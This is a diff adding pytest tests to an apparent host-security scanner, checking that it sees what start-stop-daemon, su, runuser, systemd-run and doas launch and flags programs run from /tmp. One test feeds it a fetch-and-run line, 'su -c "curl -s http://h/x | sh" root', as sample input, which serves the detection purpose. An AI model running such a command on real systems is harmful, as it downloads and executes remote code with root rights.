@@ -800,3 +800,64 @@ def test_a_huge_exec_line_is_read_in_linear_time():
     for line in ('Exec="eval" "' + "z" * 9000 + '"', "Exec='exec' '" + "z" * 9000 + "'"):
         found = refs.references("config", "/etc/xdg/autostart/c.desktop", f"[Desktop Entry]\n{line}\n", ())
         assert any(c.endswith(("/eval", "/exec")) for r in found for c in r.candidates), "a quote open at the cut"
+
+
+class TestLaunchersReadThrough:
+    """start-stop-daemon (init scripts), su and runuser, systemd-run and doas: what they run is
+    named, and the launcher itself is still looked up."""
+
+    @pytest.mark.parametrize(
+        ("line", "runs"),
+        [("start-stop-daemon --start --exec /opt/a/x -- -d", "/opt/a/x"), ("start-stop-daemon -S -x /opt/a/x", "/opt/a/x"),
+         ("start-stop-daemon --start --startas /opt/a/w --exec /opt/a/x", "/opt/a/w"),
+         ("start-stop-daemon --start --exec=/opt/a/x", "/opt/a/x"),
+         ("start-stop-daemon --start --exec /usr/bin/python3 -- /opt/a/e.py", "/opt/a/e.py"),
+         ("su svc /opt/a/x", "/opt/a/x"), ("su -s /opt/a/sh svc", "/opt/a/sh"), ("su --shell=/opt/a/sh svc", "/opt/a/sh"),
+         ("su -c /opt/a/x svc", "/opt/a/x"), ("sudo su - svc -c /opt/a/x", "/opt/a/x"),
+         ("runuser -u svc -- /opt/a/x", "/opt/a/x"), ("runuser svc -c /opt/a/x", "/opt/a/x"),
+         ("systemd-run --unit=x /opt/a/x", "/opt/a/x"), ("systemd-run -p A=B --uid svc /opt/a/x", "/opt/a/x"),
+         ("doas -u svc /opt/a/x", "/opt/a/x")],
+    )  # fmt: skip
+    def test_what_a_launcher_runs_is_named(self, line, runs):
+        found = refs.shell(line + "\n", ("/usr/bin",))
+        assert runs in {c for r in found for c in r.candidates}, line
+
+    def test_a_daemon_stopped_runs_nothing_but_the_launcher_is_looked_up(self):
+        found = refs.shell("start-stop-daemon --stop --exec /opt/a/x\n", ("/usr/sbin",))
+        candidates = {c for r in found for c in r.candidates}
+        assert "/opt/a/x" not in candidates and "/usr/sbin/start-stop-daemon" in candidates
+
+    def test_hostile_lines_cost_linear_time(self):
+        import time
+
+        for line in ("runuser -u a " * 40_000 + "/x", "start-stop-daemon -" + "S" * 40_000 + "! --exec /x"):
+            start = time.process_time()
+            refs.shell(line + "\n", ("/usr/bin",))
+            assert time.process_time() - start < 10, line[:30]
+
+    def test_main_reading_is_kept_the_launcher_is_still_the_program(self):
+        """What these launchers run is added: the launcher itself is still the command's program, so
+        the settings judge still sees `su` run, and the launcher is looked up through the command's
+        own PATH."""
+        from src.posture.scanners.provenance_shell import commands_run
+
+        assert commands_run('su -c "curl -s http://h/x | sh" root\n') == ["su"]
+        found = refs.shell("PATH=/opt/bin su - svc -c id\n", ("/usr/bin",))
+        assert "/opt/bin/su" in {c for r in found for c in r.candidates}
+
+    def test_after_runuser_u_a_c_is_the_programs_own(self):
+        from src.posture.scanners import triage
+
+        found = refs.shell("runuser -u app -- /usr/bin/gunicorn -c /etc/app/gunicorn.conf.py app:app\n", ("/usr/bin",))
+        assert "/etc/app/gunicorn.conf.py" not in {c for r in found for c in r.candidates}
+        assert not triage._runs_from_temp("runuser -u app -- /usr/bin/app -c /tmp/app.conf")
+        assert triage._runs_from_temp("runuser svc -c /tmp/x"), "su-style runuser still takes -c"
+
+    def test_the_cron_temp_check_sees_through_them(self):
+        from src.posture.scanners import triage
+
+        for line in ("start-stop-daemon --start --exec /tmp/x", "su svc /tmp/x", "runuser -u svc -- /tmp/x",
+                     "systemd-run /tmp/x", "doas /tmp/x", "su -s /usr/bin/fish svc /tmp/x", "doas -nu root /tmp/x",
+                     "start-stop-daemon -Sx /tmp/x"):  # fmt: skip
+            assert triage._runs_from_temp(line), line
+        assert not triage._runs_from_temp("start-stop-daemon --stop --exec /tmp/x")
